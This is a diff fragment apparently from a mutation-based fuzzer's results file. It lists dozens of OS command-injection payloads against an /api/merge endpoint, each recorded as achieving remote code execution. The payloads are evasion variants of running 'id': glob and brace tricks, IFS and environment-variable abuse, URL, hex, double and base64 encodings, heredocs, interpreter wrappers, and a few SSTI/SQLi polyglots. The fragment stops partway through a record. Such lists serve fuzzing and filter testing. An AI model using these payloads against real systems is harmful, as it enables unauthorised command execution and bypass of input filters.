+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "cmdi_env_var"
+    ],
+    "parent_payload": "| id",
+    "generation": 1,
+    "discovery_time": 1775340707.840996
+  },
+  {
+    "payload": "| ID",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "case_swap"
+    ],
+    "parent_payload": "| id",
+    "generation": 1,
+    "discovery_time": 1775340707.882839
+  },
+  {
+    "payload": "env X='$(id)' sh -c '$X'",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "wrapper_add"
+    ],
+    "parent_payload": "$(id)",
+    "generation": 1,
+    "discovery_time": 1775340707.930623
+  },
+  {
+    "payload": "$(id)",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "separator_swap"
+    ],
+    "parent_payload": "$(id)",
+    "generation": 1,
+    "discovery_time": 1775340707.976495
+  },
+  {
+    "payload": "`id`",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "ifs_inject"
+    ],
+    "parent_payload": "`id`",
+    "generation": 1,
+    "discovery_time": 1775340708.014716
+  },
+  {
+    "payload": "/b[i]n/id",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "cmdi_wildcard"
+    ],
+    "parent_payload": "`id`",
+    "generation": 1,
+    "discovery_time": 1775340708.058103
+  },
+  {
+    "payload": "python3 -c \"__import__('os').system('%0aid')\"",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "wrapper_add"
+    ],
+    "parent_payload": "%0aid",
+    "generation": 1,
+    "discovery_time": 1775340708.095849
+  },
+  {
+    "payload": "; ''id",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "concat_break"
+    ],
+    "parent_payload": "; id",
+    "generation": 2,
+    "discovery_time": 1775340708.152936
+  },
+  {
+    "payload": "; {i,}d",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "cmdi_brace_expand"
+    ],
+    "parent_payload": "; id",
+    "generation": 2,
+    "discovery_time": 1775340708.1949508
+  },
+  {
+    "payload": "| /bin/i?",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "glob_replace"
+    ],
+    "parent_payload": "| id",
+    "generation": 2,
+    "discovery_time": 1775340708.230579
+  },
+  {
+    "payload": "%0d%0a| id",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "newline_variant"
+    ],
+    "parent_payload": "| id",
+    "generation": 2,
+    "discovery_time": 1775340708.2698932
+  },
+  {
+    "payload": "%24%28id%29",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "encode_url"
+    ],
+    "parent_payload": "$(id)",
+    "generation": 2,
+    "discovery_time": 1775340708.3127801
+  },
+  {
+    "payload": "/???/i[d]",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "cmdi_wildcard"
+    ],
+    "parent_payload": "$(id)",
+    "generation": 2,
+    "discovery_time": 1775340708.355846
+  },
+  {
+    "payload": "%2560id%2560",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "encode_double"
+    ],
+    "parent_payload": "`id`",
+    "generation": 2,
+    "discovery_time": 1775340708.403306
+  },
+  {
+    "payload": "`id%00`",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "null_byte"
+    ],
+    "parent_payload": "`id`",
+    "generation": 2,
+    "discovery_time": 1775340708.444334
+  },
+  {
+    "payload": "${PATH%%:*}/../bin/id",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "cmdi_env_var"
+    ],
+    "parent_payload": "%0aid",
+    "generation": 2,
+    "discovery_time": 1775340708.483705
+  },
+  {
+    "payload": "python3 -c \"__import__('os').system('%0aid')\"",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "wrapper_add"
+    ],
+    "parent_payload": "%0aid",
+    "generation": 2,
+    "discovery_time": 1775340708.537426
+  },
+  {
+    "payload": "\n''id",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "concat_break"
+    ],
+    "parent_payload": "\nid",
+    "generation": 2,
+    "discovery_time": 1775340708.582726
+  },
+  {
+    "payload": "\n{i,}d",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "cmdi_brace_expand"
+    ],
+    "parent_payload": "\nid",
+    "generation": 2,
+    "discovery_time": 1775340708.62247
+  },
+  {
+    "payload": "xargs -I% sh -c '127.0.0.1\nid'<<<''",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "wrapper_add"
+    ],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 2,
+    "discovery_time": 1775340708.660737
+  },
+  {
+    "payload": "127.0.0.1\n/bin/i?",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "glob_replace"
+    ],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 2,
+    "discovery_time": 1775340708.6988852
+  },
+  {
+    "payload": "${IFS}/bin/i?",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "glob_replace"
+    ],
+    "parent_payload": "${IFS}id",
+    "generation": 2,
+    "discovery_time": 1775340708.737648
+  },
+  {
+    "payload": "${HOME%%/*}bin/id",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "cmdi_env_var"
+    ],
+    "parent_payload": "${IFS}id",
+    "generation": 2,
+    "discovery_time": 1775340708.778191
+  },
+  {
+    "payload": "\uff1b id",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "encode_unicode"
+    ],
+    "parent_payload": "; id",
+    "generation": 2,
+    "discovery_time": 1775340708.813056
+  },
+  {
+    "payload": "%0a id",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "separator_swap"
+    ],
+    "parent_payload": "; id",
+    "generation": 2,
+    "discovery_time": 1775340708.84974
+  },
+  {
+    "payload": "| id",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "encode_unicode"
+    ],
+    "parent_payload": "| id",
+    "generation": 2,
+    "discovery_time": 1775340708.886102
+  },
+  {
+    "payload": "\\x7c\\x20\\x69\\x64",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "encode_hex"
+    ],
+    "parent_payload": "| id",
+    "generation": 2,
+    "discovery_time": 1775340708.919999
+  },
+  {
+    "payload": "$(id)",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "ifs_inject"
+    ],
+    "parent_payload": "$(id)",
+    "generation": 2,
+    "discovery_time": 1775340708.955955
+  },
+  {
+    "payload": "$(id)",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "ifs_inject"
+    ],
+    "parent_payload": "$(id)",
+    "generation": 2,
+    "discovery_time": 1775340708.994677
+  },
+  {
+    "payload": "`id`",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "cmdi_tab_inject"
+    ],
+    "parent_payload": "`id`",
+    "generation": 2,
+    "discovery_time": 1775340709.031586
+  },
+  {
+    "payload": "`{i,}d`",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "cmdi_brace_expand"
+    ],
+    "parent_payload": "`id`",
+    "generation": 2,
+    "discovery_time": 1775340709.072308
+  },
+  {
+    "payload": "%0aid",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "separator_swap"
+    ],
+    "parent_payload": "%0aid",
+    "generation": 2,
+    "discovery_time": 1775340709.1148212
+  },
+  {
+    "payload": "; /bin/i?",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "glob_replace"
+    ],
+    "parent_payload": "; id",
+    "generation": 3,
+    "discovery_time": 1775340709.169285
+  },
+  {
+    "payload": "; i%00d",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "null_byte"
+    ],
+    "parent_payload": "; id",
+    "generation": 3,
+    "discovery_time": 1775340709.203557
+  },
+  {
+    "payload": "| {i,}d",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "cmdi_brace_expand"
+    ],
+    "parent_payload": "| id",
+    "generation": 3,
+    "discovery_time": 1775340709.239168
+  },
+  {
+    "payload": "|\tid",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "cmdi_tab_inject"
+    ],
+    "parent_payload": "| id",
+    "generation": 3,
+    "discovery_time": 1775340709.279118
+  },
+  {
+    "payload": "/???/??",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "cmdi_wildcard"
+    ],
+    "parent_payload": "$(id)",
+    "generation": 3,
+    "discovery_time": 1775340709.319082
+  },
+  {
+    "payload": "$(/bin/i?)",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "glob_replace"
+    ],
+    "parent_payload": "$(id)",
+    "generation": 3,
+    "discovery_time": 1775340709.358092
+  },
+  {
+    "payload": "echo YGlkYA== | base64 -d | sh",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "encode_base64"
+    ],
+    "parent_payload": "`id`",
+    "generation": 3,
+    "discovery_time": 1775340709.3987882
+  },
+  {
+    "payload": "`id`",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "separator_swap"
+    ],
+    "parent_payload": "`id`",
+    "generation": 3,
+    "discovery_time": 1775340709.435683
+  },
+  {
+    "payload": "%0aid{{config}}'OR'1'='1",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "polyglot"
+    ],
+    "parent_payload": "%0aid",
+    "generation": 3,
+    "discovery_time": 1775340709.480556
+  },
+  {
+    "payload": "%e5%98%8a%e5%98%8d%0aid",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "newline_variant"
+    ],
+    "parent_payload": "%0aid",
+    "generation": 3,
+    "discovery_time": 1775340709.524353
+  },
+  {
+    "payload": "sh<<EOF\n\nid\nEOF",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "cmdi_heredoc"
+    ],
+    "parent_payload": "\nid",
+    "generation": 3,
+    "discovery_time": 1775340709.572146
+  },
+  {
+    "payload": "xargs -I% sh -c '\nid'<<<''",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "wrapper_add"
+    ],
+    "parent_payload": "\nid",
+    "generation": 3,
+    "discovery_time": 1775340709.607828
+  },
+  {
+    "payload": "/bin/i$()d",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "cmdi_wildcard"
+    ],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 3,
+    "discovery_time": 1775340709.6425312
+  },
+  {
+    "payload": "/???/i?",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "cmdi_env_var"
+    ],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 3,
+    "discovery_time": 1775340709.678025
+  },
+  {
+    "payload": "sh<<EOF\n${IFS}id\nEOF",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "cmdi_heredoc"
+    ],
+    "parent_payload": "${IFS}id",
+    "generation": 3,
+    "discovery_time": 1775340709.716616
+  },
+  {
+    "payload": "${IFS}/bin/i?",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "glob_replace"
+    ],
+    "parent_payload": "${IFS}id",
+    "generation": 3,
+    "discovery_time": 1775340709.7581801
+  },
+  {
+    "payload": "sh<<EOF\n; id\nEOF",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "cmdi_heredoc"
+    ],
+    "parent_payload": "; id",
+    "generation": 3,
+    "discovery_time": 1775340709.795448
+  },
+  {
+    "payload": "; ''id",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "concat_break"
+    ],
+    "parent_payload": "; id",
+    "generation": 3,
+    "discovery_time": 1775340709.831778
+  },
+  {
+    "payload": "| \"\"id",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "concat_break"
+    ],
+    "parent_payload": "| id",
+    "generation": 3,
+    "discovery_time": 1775340709.8702762
+  },
+  {
+    "payload": "| %00id",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "null_byte"
+    ],
+    "parent_payload": "| id",
+    "generation": 3,
+    "discovery_time": 1775340709.9091141
+  },
+  {
+    "payload": "$({i,}d)",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "cmdi_brace_expand"
+    ],
+    "parent_payload": "$(id)",
+    "generation": 3,
+    "discovery_time": 1775340709.9501078
+  },
+  {
+    "payload": "%2524%2528id%2529",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "encode_double"
+    ],
+    "parent_payload": "$(id)",
+    "generation": 3,
+    "discovery_time": 1775340709.9887428
+  },
+  {
+    "payload": "sh<<EOF\n`id`\nEOF",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "cmdi_heredoc"
+    ],
+    "parent_payload": "`id`",
+    "generation": 3,
+    "discovery_time": 1775340710.0300522
+  },
+  {
+    "payload": "${HOME%%/*}bin/id",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "cmdi_env_var"
+    ],
+    "parent_payload": "`id`",
+    "generation": 3,
+    "discovery_time": 1775340710.073938
+  },
+  {
+    "payload": "%0aid",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "case_swap"
+    ],
+    "parent_payload": "%0aid",
+    "generation": 3,
+    "discovery_time": 1775340710.118675
+  },
+  {
+    "payload": "find / -name id -exec {} \\;",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "wrapper_add"
+    ],
+    "parent_payload": "; id",
+    "generation": 4,
+    "discovery_time": 1775340710.1789608
+  },
+  {
+    "payload": "; id",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "encode_unicode"
+    ],
+    "parent_payload": "; id",
+    "generation": 4,
+    "discovery_time": 1775340710.2225542
+  },
+  {
+    "payload": "/???/i?",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "cmdi_env_var"
+    ],
+    "parent_payload": "| id",
+    "generation": 4,
+    "discovery_time": 1775340710.261387
+  },
+  {
+    "payload": "| {i,}d",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "cmdi_brace_expand"
+    ],
+    "parent_payload": "| id",
+    "generation": 4,
+    "discovery_time": 1775340710.297278
+  },
+  {
+    "payload": "sh <(echo '$(id)')",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "cmdi_proc_subst"
+    ],
+    "parent_payload": "$(id)",
+    "generation": 4,
+    "discovery_time": 1775340710.337473
+  },
+  {
+    "payload": "/???/i[d]",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "cmdi_wildcard"
+    ],
+    "parent_payload": "$(id)",
+    "generation": 4,
+    "discovery_time": 1775340710.380239
+  },
+  {
+    "payload": "${PATH%%:*}/../bin/id",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "cmdi_env_var"
+    ],
+    "parent_payload": "`id`",
+    "generation": 4,
+    "discovery_time": 1775340710.422894
+  },
+  {
+    "payload": "`id`../{{7*7}}",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "polyglot"
+    ],
+    "parent_payload": "`id`",
+    "generation": 4,
+    "discovery_time": 1775340710.461916
+  },
+  {
+    "payload": "echo JTBhaWQ= | base64 -d | sh",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "encode_base64"
+    ],
+    "parent_payload": "%0aid",
+    "generation": 4,
+    "discovery_time": 1775340710.505431
+  },
+  {
+    "payload": "perl -e 'system(\"%0aid\")'",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "wrapper_add"
+    ],
+    "parent_payload": "%0aid",
+    "generation": 4,
+    "discovery_time": 1775340710.554293
+  },
+  {
+    "payload": "/bin/i$()d",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "cmdi_wildcard"
+    ],
+    "parent_payload": "\nid",
+    "generation": 4,
+    "discovery_time": 1775340710.59777
+  },
+  {
+    "payload": "env X='\nid' sh -c '$X'",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "wrapper_add"
+    ],
+    "parent_payload": "\nid",
+    "generation": 4,
+    "discovery_time": 1775340710.639811
+  },
+  {
+    "payload": "127.0.0.1\nid",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "separator_swap"
+    ],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 4,
+    "discovery_time": 1775340710.680535
+  },
+  {
+    "payload": "127.0.0.1\nid",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "separator_swap"
+    ],
+    "parent_payload": "127.0.0.1\nid",
+    "generation": 4,
+    "discovery_time": 1775340710.7226791
+  },
+  {
+    "payload": "${IFS\"\"}id",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "concat_break"
+    ],
+    "parent_payload": "${IFS}id",
+    "generation": 4,
+    "discovery_time": 1775340710.7675111
+  },
+  {
+    "payload": "%24%7BIFS%7Did",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "encode_url"
+    ],
+    "parent_payload": "${IFS}id",
+    "generation": 4,
+    "discovery_time": 1775340710.8051379
+  },
+  {
+    "payload": "echo OyBpZA== | base64 -d | sh",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "encode_base64"
+    ],
+    "parent_payload": "; id",
+    "generation": 4,
+    "discovery_time": 1775340710.8455522
+  },
+  {
+    "payload": "\\x3b\\x20\\x69\\x64",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "encode_hex"
+    ],
+    "parent_payload": "; id",
+    "generation": 4,
+    "discovery_time": 1775340710.8839839
+  },
+  {
+    "payload": "| /bin/i?",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "glob_replace"
+    ],
+    "parent_payload": "| id",
+    "generation": 4,
+    "discovery_time": 1775340710.92485
+  },
+  {
+    "payload": "%257C%2520id",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "encode_double"
+    ],
+    "parent_payload": "| id",
+    "generation": 4,
+    "discovery_time": 1775340710.961697
+  },
+  {
+    "payload": "$(id)",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "separator_swap"
+    ],
+    "parent_payload": "$(id)",
+    "generation": 4,
+    "discovery_time": 1775340711.000437
+  },
+  {
+    "payload": "\\x24\\x28\\x69\\x64\\x29",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "encode_hex"
+    ],
+    "parent_payload": "$(id)",
+    "generation": 4,
+    "discovery_time": 1775340711.038721
+  },
+  {
+    "payload": "`id`",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "ifs_inject"
+    ],
+    "parent_payload": "`id`",
+    "generation": 4,
+    "discovery_time": 1775340711.078013
+  },
+  {
+    "payload": "`id`",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "encode_unicode"
+    ],
+    "parent_payload": "`id`",
+    "generation": 4,
+    "discovery_time": 1775340711.1171808
+  },
+  {
+    "payload": "%0a\"\"id",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "concat_break"
+    ],
+    "parent_payload": "%0aid",
+    "generation": 4,
+    "discovery_time": 1775340711.158405
+  },
+  {
+    "payload": "%3B%20id",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "encode_url"
+    ],
+    "parent_payload": "; id",
+    "generation": 5,
+    "discovery_time": 1775340715.03273
+  },
+  {
+    "payload": "\n; id",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "newline_variant"
+    ],
+    "parent_payload": "; id",
+    "generation": 5,
+    "discovery_time": 1775340715.0671308
+  },
+  {
+    "payload": "|\tid",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "cmdi_tab_inject"
+    ],
+    "parent_payload": "| id",
+    "generation": 5,
+    "discovery_time": 1775340715.102529
+  },
+  {
+    "payload": "%0a id",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "separator_swap"
+    ],
+    "parent_payload": "| id",
+    "generation": 5,
+    "discovery_time": 1775340715.136159
+  },
+  {
+    "payload": "/???/i[d]",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "cmdi_wildcard"
+    ],
+    "parent_payload": "$(id)",
+    "generation": 5,
+    "discovery_time": 1775340715.169792
+  },
+  {
+    "payload": "$(id)",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "separator_swap"
+    ],
+    "parent_payload": "$(id)",
+    "generation": 5,
+    "discovery_time": 1775340715.202749
+  },
+  {
+    "payload": "`id`{{constructor.constructor(\"return this\")()}}",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "polyglot"
+    ],
+    "parent_payload": "`id`",
+    "generation": 5,
+    "discovery_time": 1775340715.238357
+  },
+  {
+    "payload": "sh <(echo '`id`')",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "cmdi_proc_subst"
+    ],
+    "parent_payload": "`id`",
+    "generation": 5,
+    "discovery_time": 1775340715.273729
+  },
+  {
+    "payload": "%0a''id",
+    "endpoint": "/api/merge",
+    "param": "json_body",
+    "vuln_type": "cmdi",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "concat_break"
+    ],
+    "parent_payload": "%0aid",
+    "generation": 5,
